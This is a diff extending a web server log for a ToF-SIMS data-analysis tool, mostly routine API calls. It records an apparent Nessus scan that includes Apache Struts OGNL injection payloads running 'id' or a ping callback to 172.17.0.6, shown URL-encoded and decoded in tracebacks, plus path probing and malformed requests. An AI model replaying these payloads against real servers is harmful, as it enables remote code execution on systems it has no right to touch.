@@ -11243,3 +11243,1331 @@ ConnectionResetError: [Errno 104] Connection reset by peer
 2026-12-09 15:32:39,402 INFO 127.0.0.1 - "POST /api/pca HTTP/1.1" 200 -
 2026-12-09 15:35:45,572 INFO 127.0.0.1 - "POST /api/pca HTTP/1.1" 200 -
 2026-12-09 15:36:18,472 INFO 127.0.0.1 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-09 15:37:03,825 INFO 10.96.24.11 - "GET /axis2/services/CUPMService/ping HTTP/1.1" 404 -
+2026-12-09 15:37:03,831 INFO 10.96.24.11 - "GET /dfcweb/lib/cupm/nls/applicationproperties.js HTTP/1.1" 404 -
+2026-12-09 15:37:03,925 INFO 10.96.24.11 - "GET /emsam/index.html HTTP/1.1" 404 -
+2026-12-09 15:37:16,920 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-09 15:37:28,513 INFO 127.0.0.1 - "POST /api/export HTTP/1.1" 200 -
+2026-12-09 15:37:44,869 ERROR 500 GET %24%7B%28%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS%29.%28%23ct%3D%23request%5B%27struts.valueStack%27%5D.context%29.%28%23cr%3D%23ct%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D%29.%28%23ou%3D%23cr.getInstance%28%40com.opensymphony.xwork2.ognl.OgnlUtil%40class%29%29.%28%23ou.getExcludedPackageNames%28%29.clear%28%29%29.%28%23ou.getExcludedClasses%28%29.clear%28%29%29.%28%23ct.setMemberAccess%28%23dm%29%29.%28%23cmd%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%27ping%20-c%203%20-p%2051314e50636d38716373%20172.17.0.6%27%29%29%7D//:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 227, in do_GET
+    return self._static(u.path)
+           ^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 237, in _static
+    if store.root not in f.parents or not f.is_file() or f.suffix.lower() not in STATIC_OK:
+                                          ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 894, in is_file
+    return S_ISREG(self.stat().st_mode)
+                   ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 842, in stat
+    return os.stat(self, follow_symlinks=follow_symlinks)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+OSError: [Errno 36] File name too long: "/mnt/ceph_drive/processed/${(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#ct=#request['struts.valueStack'].context).(#cr=#ct['com.opensymphony.xwork2.ActionContext.container']).(#ou=#cr.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ou.getExcludedPackageNames().clear()).(#ou.getExcludedClasses().clear()).(#ct.setMemberAccess(#dm)).(#cmd=@java.lang.Runtime@getRuntime().exec('ping -c 3 -p 51314e50636d38716373 172.17.0.6'))}"
+
+2026-12-09 15:37:44,869 INFO 10.96.24.11 - "GET %24%7B%28%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS%29.%28%23ct%3D%23request%5B%27struts.valueStack%27%5D.context%29.%28%23cr%3D%23ct%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D%29.%28%23ou%3D%23cr.getInstance%28%40com.opensymphony.xwork2.ognl.OgnlUtil%40class%29%29.%28%23ou.getExcludedPackageNames%28%29.clear%28%29%29.%28%23ou.getExcludedClasses%28%29.clear%28%29%29.%28%23ct.setMemberAccess%28%23dm%29%29.%28%23cmd%3D%40java.lang.Runtime%40getRuntime%28%29.exec%28%27ping%20-c%203%20-p%2051314e50636d38716373%20172.17.0.6%27%29%29%7D// HTTP/1.1" 500 -
+2026-12-09 15:37:47,112 INFO 10.96.24.11 - "POST / HTTP/1.1" 404 -
+2026-12-09 15:37:47,472 INFO 10.96.24.11 - "GET //(%23mem=%23_memberAccess%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS)%3f@java.lang.Runtime@getRuntime().exec(%23parameters.cmd[0]):index.xhtml?cmd=ping%20%2dc%203%20%2dp%2046396644616d477a4961%20172.17.0.6 HTTP/1.1" 404 -
+2026-12-09 15:38:00,013 ERROR 500 GET %24%7B%28%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23a%3D@java.lang.Runtime@getRuntime%28%29.exec%28%27ping%20-c%203%20-p%2051314e50636d38716373%20172.17.0.6%27%29.getInputStream%28%29%2C%23b%3Dnew%20java.io.InputStreamReader%28%23a%29%2C%23c%3Dnew%20%20java.io.BufferedReader%28%23b%29%2C%23d%3Dnew%20char%5B51020%5D%2C%23c.read%28%23d%29%2C%23sbtest%3D@org.apache.struts2.ServletActionContext@getResponse%28%29.getWriter%28%29%2C%23sbtest.println%28%23d%29%2C%23sbtest.close%28%29%29%7D//:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 227, in do_GET
+    return self._static(u.path)
+           ^^^^^^^^^^^^^^^^^^^^
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 237, in _static
+    if store.root not in f.parents or not f.is_file() or f.suffix.lower() not in STATIC_OK:
+                                          ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 894, in is_file
+    return S_ISREG(self.stat().st_mode)
+                   ^^^^^^^^^^^
+  File "/usr/lib/python3.12/pathlib.py", line 842, in stat
+    return os.stat(self, follow_symlinks=follow_symlinks)
+           ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+OSError: [Errno 36] File name too long: '/mnt/ceph_drive/processed/${(#_memberAccess["allowStaticMethodAccess"]=true,#a=@java.lang.Runtime@getRuntime().exec(\'ping -c 3 -p 51314e50636d38716373 172.17.0.6\').getInputStream(),#b=new java.io.InputStreamReader(#a),#c=new  java.io.BufferedReader(#b),#d=new char[51020],#c.read(#d),#sbtest=@org.apache.struts2.ServletActionContext@getResponse().getWriter(),#sbtest.println(#d),#sbtest.close())}'
+
+2026-12-09 15:38:00,013 INFO 10.96.24.11 - "GET %24%7B%28%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23a%3D@java.lang.Runtime@getRuntime%28%29.exec%28%27ping%20-c%203%20-p%2051314e50636d38716373%20172.17.0.6%27%29.getInputStream%28%29%2C%23b%3Dnew%20java.io.InputStreamReader%28%23a%29%2C%23c%3Dnew%20%20java.io.BufferedReader%28%23b%29%2C%23d%3Dnew%20char%5B51020%5D%2C%23c.read%28%23d%29%2C%23sbtest%3D@org.apache.struts2.ServletActionContext@getResponse%28%29.getWriter%28%29%2C%23sbtest.println%28%23d%29%2C%23sbtest.close%28%29%29%7D// HTTP/1.1" 500 -
+2026-12-09 15:38:02,220 INFO 10.96.24.11 - "GET /?tag=tenable-108392473&method%3a%23_memberAccess%3d%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS,%23writer%3d%40org.apache.struts2.ServletActionContext%40getResponse().getWriter(),%23writer.println(%23parameters.tag[0]),%23writer.flush(),%23writer.close HTTP/1.1" 200 -
+2026-12-09 15:38:02,229 INFO 10.96.24.11 - "GET /?action:%25{(new+java.lang.ProcessBuilder(new+java.lang.String[]{'id'})).start()} HTTP/1.1" 200 -
+2026-12-09 15:38:02,234 INFO 10.96.24.11 - "GET /?redirect:${%23req%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletRequest'),%23webroot%3d%23req.getSession().getServletContext().getRealPath('/'),%23resp%3d%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse').getWriter(),%23resp.print('At%201796848682%20Nessus%20found%20the%20path%20is%20'),%23resp.println(%23webroot),%23resp.flush(),%23resp.close()} HTTP/1.1" 200 -
+2026-12-09 15:38:02,336 INFO 10.96.24.11 - "GET /?redirect:$%7b%23context%5b%27xwork.MethodAccessor.denyMethodExecution%27%5d%3dfalse%2c%23f%3d%23_memberAccess.getClass%28%29.getDeclaredField%28%27allowStaticMethodAccess%27%29%2c%23f.setAccessible%28true%29%2c%23f.set%28%23_memberAccess%2ctrue%29%2c@org.apache.commons.io.IOUtils@toString%28@java.lang.Runtime@getRuntime%28%29.exec%28%27ping%20-c%203%20-p686a6f52696c35333351%20172.17.0.6%27%29.getInputStream%28%29%29%7d HTTP/1.1" 200 -
+2026-12-09 15:38:02,613 INFO 10.96.24.11 - "GET //${%23context['xwork.MethodAccessor.denyMethodExecution']=!(%23_memberAccess['allowStaticMethodAccess']=true),(@java.lang.Runtime@getRuntime()).exec('id').waitFor()}.action HTTP/1.1" 404 -
+2026-12-09 15:38:02,635 INFO 10.96.24.11 - "POST /flex2gateway/http HTTP/1.1" 404 -
+2026-12-09 15:38:02,717 INFO 10.96.24.11 - "POST /messagebroker/http HTTP/1.1" 404 -
+2026-12-09 15:38:02,724 INFO 10.96.24.11 - "POST /blazeds/messagebroker/http HTTP/1.1" 404 -
+2026-12-09 15:38:02,731 INFO 10.96.24.11 - "POST /lcds/messagebroker/http HTTP/1.1" 404 -
+2026-12-09 15:38:04,399 INFO 10.96.24.11 - "GET /?redirect:%24%7B57550614%2b16044095%7D HTTP/1.1" 200 -
+2026-12-09 15:38:15,119 INFO 10.96.24.11 - "GET %24%7B%7B57550614+16044095%7D%7D// HTTP/1.1" 404 -
+2026-12-09 15:40:57,205 INFO 127.0.0.1 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-09 15:42:19,294 INFO 127.0.0.1 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-09 15:45:31,164 INFO 127.0.0.1 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-09 15:46:02,879 INFO 127.0.0.1 - "POST /api/export HTTP/1.1" 200 -
+2026-12-11 12:08:43,029 INFO serving /mnt/ceph_drive/processed on http://0.0.0.0:8765/  (log: /home/cloud/tof_sims_driver/sims_server.log)
+2026-12-11 12:08:43,030 INFO uploads enabled -> /mnt/ceph_drive/processed_uploads (anyone who can reach this port can upload; use --no-upload to disable)
+2026-12-11 12:35:51,584 INFO 10.53.36.77 - "GET / HTTP/1.1" 200 -
+2026-12-11 12:35:51,994 INFO 10.53.36.77 - "GET / HTTP/1.1" 200 -
+2026-12-11 12:35:52,529 INFO 10.53.36.77 - "GET /flutter_bootstrap.js HTTP/1.1" 200 -
+2026-12-11 12:35:52,803 INFO 10.53.36.77 - "GET /manifest.json HTTP/1.1" 200 -
+2026-12-11 12:35:55,644 INFO 10.53.36.77 - "GET /main.dart.js HTTP/1.1" 200 -
+2026-12-11 12:36:01,402 INFO 10.53.36.77 - "GET /assets/FontManifest.json HTTP/1.1" 200 -
+2026-12-11 12:36:01,727 INFO 10.53.36.77 - "GET /assets/fonts/MaterialIcons-Regular.otf HTTP/1.1" 200 -
+2026-12-11 12:36:01,733 INFO 10.53.36.77 - "GET /assets/packages/cupertino_icons/assets/CupertinoIcons.ttf HTTP/1.1" 200 -
+2026-12-11 12:36:02,108 INFO 10.53.36.77 - "GET /app.html HTTP/1.1" 200 -
+2026-12-11 12:36:02,425 INFO 10.53.36.77 - "GET /plotly.js HTTP/1.1" 200 -
+2026-12-11 12:36:10,201 INFO 10.53.36.77 - "GET /api/config HTTP/1.1" 200 -
+2026-12-11 12:36:10,203 INFO 10.53.36.77 - "GET /api/upload/status HTTP/1.1" 200 -
+2026-12-11 12:36:10,266 INFO 10.53.36.77 - "GET /api/samples HTTP/1.1" 200 -
+2026-12-11 12:36:11,135 INFO 10.53.36.77 - "GET /api/peaks HTTP/1.1" 200 -
+2026-12-11 12:36:12,575 INFO 10.53.36.77 - "GET /api/spectrum?sample=6PPD_pos3&bin=0.02 HTTP/1.1" 200 -
+2026-12-11 12:36:14,788 INFO 10.53.36.77 - "GET /api/image?sample=6PPD_pos3&all=1 HTTP/1.1" 200 -
+2026-12-11 12:36:16,144 INFO 10.53.36.77 - "GET /api/image?sample=6PPD_pos3&lo=0&hi=900 HTTP/1.1" 200 -
+2026-12-11 12:42:29,740 INFO 10.53.36.77 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-11 12:46:13,115 INFO 10.53.36.77 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-11 12:56:36,286 INFO 10.53.36.77 - "POST /api/pca HTTP/1.1" 200 -
+2026-12-11 13:31:40,916 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 404, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+                           ^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-11 13:32:02,021 INFO 10.96.24.11 - "GET / HTTP/1.0" 200 -
+2026-12-11 13:32:44,421 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:44,719 INFO 10.96.24.11 - "GET / HTTP/1.0" 200 -
+2026-12-11 13:32:45,025 INFO 10.96.24.11 - "GET /" 200 -
+2026-12-11 13:32:46,337 ERROR connection error:
+Traceback (most recent call last):
+  File "/home/cloud/tof_sims_driver/src/tof_sims_driver/server.py", line 128, in handle_one_request
+    super().handle_one_request()
+  File "/usr/lib/python3.12/http/server.py", line 404, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+                           ^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/usr/lib/python3.12/socket.py", line 707, in readinto
+    return self._sock.recv_into(b)
+           ^^^^^^^^^^^^^^^^^^^^^^^
+ConnectionResetError: [Errno 104] Connection reset by peer
+
+2026-12-11 13:32:47,422 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:47,422 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:47,928 INFO 10.96.24.11 - "GET /properties/description.dhtml HTTP/1.1" 404 -
+2026-12-11 13:32:47,928 INFO 10.96.24.11 - "GET /aboutprinter.html HTTP/1.1" 404 -
+2026-12-11 13:32:48,326 INFO 10.96.24.11 - "GET /properties/configuration.php?tab=Status HTTP/1.1" 404 -
+2026-12-11 13:32:48,412 INFO 10.96.24.11 - "GET /properties/configuration.php?tab=Status HTTP/1.1" 404 -
+2026-12-11 13:32:48,823 INFO 10.96.24.11 - "GET /header.php?tab=status HTTP/1.1" 404 -
+2026-12-11 13:32:48,931 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:49,612 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:49,717 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:50,231 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:50,521 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:51,015 INFO 10.96.24.11 - "GET /login.php HTTP/1.1" 404 -
+2026-12-11 13:32:51,420 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('GNUTELLA')
+2026-12-11 13:32:51,420 INFO 10.96.24.11 - "GNUTELLA CONNECT/0.6" 400 -
+2026-12-11 13:32:51,528 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('GNUTELLA')
+2026-12-11 13:32:51,528 INFO 10.96.24.11 - "GNUTELLA CONNECT/0.4" 400 -
+2026-12-11 13:32:51,623 INFO 10.96.24.11 - "GET /this_server/all_settings.shtml HTTP/1.1" 404 -
+2026-12-11 13:32:52,019 INFO 10.96.24.11 - "GET /login.html HTTP/1.1" 404 -
+2026-12-11 13:32:52,214 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:52,723 INFO 10.96.24.11 - "GET /Home.do HTTP/1.1" 404 -
+2026-12-11 13:32:52,812 INFO 10.96.24.11 - "GET /authenticate/login HTTP/1.1" 404 -
+2026-12-11 13:32:53,416 INFO 10.96.24.11 - "GET /start.js HTTP/1.1" 404 -
+2026-12-11 13:32:53,417 INFO 10.96.24.11 - code 400, message Bad request version ('Secure-HTTP/1.4')
+2026-12-11 13:32:53,417 INFO 10.96.24.11 - "Secure * Secure-HTTP/1.4" 400 -
+2026-12-11 13:32:53,629 INFO 10.96.24.11 - code 400, message Bad request version ('request')
+2026-12-11 13:32:53,629 INFO 10.96.24.11 - "some invalid request" 400 -
+2026-12-11 13:32:54,030 INFO 10.96.24.11 - "GET /tmui/ HTTP/1.1" 404 -
+2026-12-11 13:32:54,521 INFO 10.96.24.11 - "GET http://rfi.nessus.org:80/check_proxy.html HTTP/1.0" 404 -
+2026-12-11 13:32:54,614 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:32:54,616 INFO 10.96.24.11 - "GET /admin_ui/mas/ent/login.html HTTP/1.1" 404 -
+2026-12-11 13:32:55,422 INFO 10.96.24.11 - "GET /netmri/config/userAdmin/login.tdf HTTP/1.1" 404 -
+2026-12-11 13:32:55,829 INFO 10.96.24.11 - "GET // HTTP/1.1" 200 -
+2026-12-11 13:32:55,830 INFO 10.96.24.11 - "GET /intruvert/jsp/admin/Login.jsp HTTP/1.1" 404 -
+2026-12-11 13:32:56,212 INFO 10.96.24.11 - "GET /commoncgi/servlet/CCGIServlet?ApHost=PDT_InterScan_NT&CGIAlias=PDT_InterScan_NT&File=logout.htm HTTP/1.1" 404 -
+2026-12-11 13:32:56,313 INFO 10.96.24.11 - "GET /scgi-bin/platform.cgi HTTP/1.1" 404 -
+2026-12-11 13:32:56,623 INFO 10.96.24.11 - "GET /xmldata?item=All HTTP/1.1" 404 -
+2026-12-11 13:32:56,826 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:56,827 INFO 10.96.24.11 - "GET /robots.txt HTTP/1.1" 404 -
+2026-12-11 13:32:56,915 INFO 10.96.24.11 - "GET /admin/login.do HTTP/1.1" 404 -
+2026-12-11 13:32:57,313 INFO 10.96.24.11 - "GET /upnp/BasicDevice.xml HTTP/1.1" 404 -
+2026-12-11 13:32:57,430 INFO 10.96.24.11 - "GET /sitemap.xml HTTP/1.1" 404 -
+2026-12-11 13:32:57,516 INFO 10.96.24.11 - "GET /en/main.js HTTP/1.1" 404 -
+2026-12-11 13:32:57,632 INFO 10.96.24.11 - "GET /MSWSMTP/Common/Authentication/Logon.aspx HTTP/1.1" 404 -
+2026-12-11 13:32:57,823 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:32:58,215 INFO 10.96.24.11 - "GET /.cobalt HTTP/1.1" 404 -
+2026-12-11 13:32:58,230 INFO 10.96.24.11 - "GET /mgmt/login?dest=%2Fmgmt%2Fgui%3Fp%3Dhome&reason=&username= HTTP/1.1" 404 -
+2026-12-11 13:32:59,124 INFO 10.96.24.11 - "GET /admin.back HTTP/1.1" 404 -
+2026-12-11 13:32:59,315 INFO 10.96.24.11 - "GET /dms2/Login.jsp HTTP/1.1" 404 -
+2026-12-11 13:33:00,224 INFO 10.96.24.11 - "GET /file HTTP/1.1" 404 -
+2026-12-11 13:33:00,319 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:33:01,324 INFO 10.96.24.11 - "GET /wavemaster.internal HTTP/1.1" 404 -
+2026-12-11 13:33:01,332 INFO 10.96.24.11 - "GET /home.htm HTTP/1.1" 404 -
+2026-12-11 13:33:01,923 INFO 10.96.24.11 - code 501, message Unsupported method ('NGOLTK')
+2026-12-11 13:33:01,924 INFO 10.96.24.11 - "NGOLTK / HTTP/1.1" 501 -
+2026-12-11 13:33:02,013 INFO 10.96.24.11 - "GET /sws/data/sws_data.js HTTP/1.1" 404 -
+2026-12-11 13:33:02,726 INFO 10.96.24.11 - "GET /wcd/system.xml HTTP/1.1" 404 -
+2026-12-11 13:33:03,122 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:03,520 INFO 10.96.24.11 - "GET /js/Device.js HTTP/1.1" 404 -
+2026-12-11 13:33:04,318 INFO 10.96.24.11 - "GET /ptz.htm HTTP/1.1" 404 -
+2026-12-11 13:33:04,818 INFO 10.96.24.11 - "OPTIONS / HTTP/1.1" 204 -
+2026-12-11 13:33:05,013 INFO 10.96.24.11 - "GET /admin/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:33:05,018 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.html HTTP/1.1" 404 -
+2026-12-11 13:33:05,411 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:05,418 INFO 10.96.24.11 - "GET /loginMsg.js HTTP/1.1" 404 -
+2026-12-11 13:33:05,614 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.cgi HTTP/1.1" 404 -
+2026-12-11 13:33:06,124 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:06,211 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:06,421 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.sh HTTP/1.1" 404 -
+2026-12-11 13:33:06,917 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.pl HTTP/1.1" 404 -
+2026-12-11 13:33:07,121 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.inc HTTP/1.1" 404 -
+2026-12-11 13:33:07,326 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.shtml HTTP/1.1" 404 -
+2026-12-11 13:33:07,524 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.asp HTTP/1.1" 404 -
+2026-12-11 13:33:07,822 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.php HTTP/1.1" 404 -
+2026-12-11 13:33:07,927 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.php3 HTTP/1.1" 404 -
+2026-12-11 13:33:08,127 INFO 10.96.24.11 - "GET /U0QUIwXUoTEo.cfm HTTP/1.1" 404 -
+2026-12-11 13:33:08,326 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.html HTTP/1.1" 404 -
+2026-12-11 13:33:08,618 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.cgi HTTP/1.1" 404 -
+2026-12-11 13:33:08,925 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.sh HTTP/1.1" 404 -
+2026-12-11 13:33:09,216 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.pl HTTP/1.1" 404 -
+2026-12-11 13:33:09,420 INFO 10.96.24.11 - code 400, message Bad request version ("´6COòS{¼\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:33:09,420 INFO 10.96.24.11 - " Säû8í3JÝs£ì[IqÞÛmåvÑ\mPyÉÐ  ]YÃÂs7Q«Î9Yëzà±ì´6COòS{¼ ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:33:09,521 INFO 10.96.24.11 - code 400, message Bad request version ('\x0f\x92Y\x92U¨ä')
+2026-12-11 13:33:09,521 INFO 10.96.24.11 - " gº)CîÈÎóX-¥E=#ú¹3_,s`Mm !ìYU¨ä" 400 -
+2026-12-11 13:33:09,523 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.inc HTTP/1.1" 404 -
+2026-12-11 13:33:09,812 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.shtml HTTP/1.1" 404 -
+2026-12-11 13:33:10,017 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.asp HTTP/1.1" 404 -
+2026-12-11 13:33:10,217 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.php HTTP/1.1" 404 -
+2026-12-11 13:33:10,416 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.php3 HTTP/1.1" 404 -
+2026-12-11 13:33:10,529 INFO 10.96.24.11 - "GET /cgi-bin/U0QUIwXUoTEo.cfm HTTP/1.1" 404 -
+2026-12-11 13:33:10,816 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.html HTTP/1.1" 404 -
+2026-12-11 13:33:10,931 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.cgi HTTP/1.1" 404 -
+2026-12-11 13:33:11,117 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.sh HTTP/1.1" 404 -
+2026-12-11 13:33:11,316 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.pl HTTP/1.1" 404 -
+2026-12-11 13:33:11,619 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x06\x8e\x01\x00\x06\x8a\x03\x03hëÑDÐöÌÕ"v¾\x08\x03\x02D:\xad·o×fÿxèìd²Å"åR¿')
+2026-12-11 13:33:11,619 INFO 10.96.24.11 - " hëÑDÐöÌÕ"v¾D:­·o×fÿxèìd²Å"åR¿ ZhÙàþÏôH¦Xº¢tópIå8niá¿(AÌ ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:33:11,621 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.inc HTTP/1.1" 404 -
+2026-12-11 13:33:11,822 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.shtml HTTP/1.1" 404 -
+2026-12-11 13:33:12,029 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.asp HTTP/1.1" 404 -
+2026-12-11 13:33:12,225 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.php HTTP/1.1" 404 -
+2026-12-11 13:33:12,518 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.php3 HTTP/1.1" 404 -
+2026-12-11 13:33:12,815 INFO 10.96.24.11 - "GET /scripts/U0QUIwXUoTEo.cfm HTTP/1.1" 404 -
+2026-12-11 13:33:13,115 INFO 10.96.24.11 - "GET /ext-js/app/common/zld_product_spec.js HTTP/1.1" 404 -
+2026-12-11 13:33:13,426 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:13,812 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:14,021 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:14,322 INFO 10.96.24.11 - code 400, message Bad request version ("|Y=ùg\x04ëÅ\x04£xÎ»õÈ)3\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:33:14,322 INFO 10.96.24.11 - " ¼ùCÑõìBZVÌRñI[M[Kwîm£Em ó)V;åïÂa'*&	|Y=ùgëÅ£xÎ»õÈ)3 ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:33:14,616 INFO 10.96.24.11 - code 501, message Unsupported method ('TRACE')
+2026-12-11 13:33:14,616 INFO 10.96.24.11 - "TRACE /Nessus98285666.html HTTP/1.1" 501 -
+2026-12-11 13:33:14,722 INFO 10.96.24.11 - code 501, message Unsupported method ('TRACK')
+2026-12-11 13:33:14,722 INFO 10.96.24.11 - "TRACK /Nessus98285666.html HTTP/1.1" 501 -
+2026-12-11 13:33:15,020 INFO 10.96.24.11 - "GET /xampp/index.php HTTP/1.1" 404 -
+2026-12-11 13:33:15,234 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:15,522 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:33:15,714 INFO 10.96.24.11 - code 400, message Bad request version ("0\x90\x1an-d\x9ef\x15;\x88È\x9dò\\²åU\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
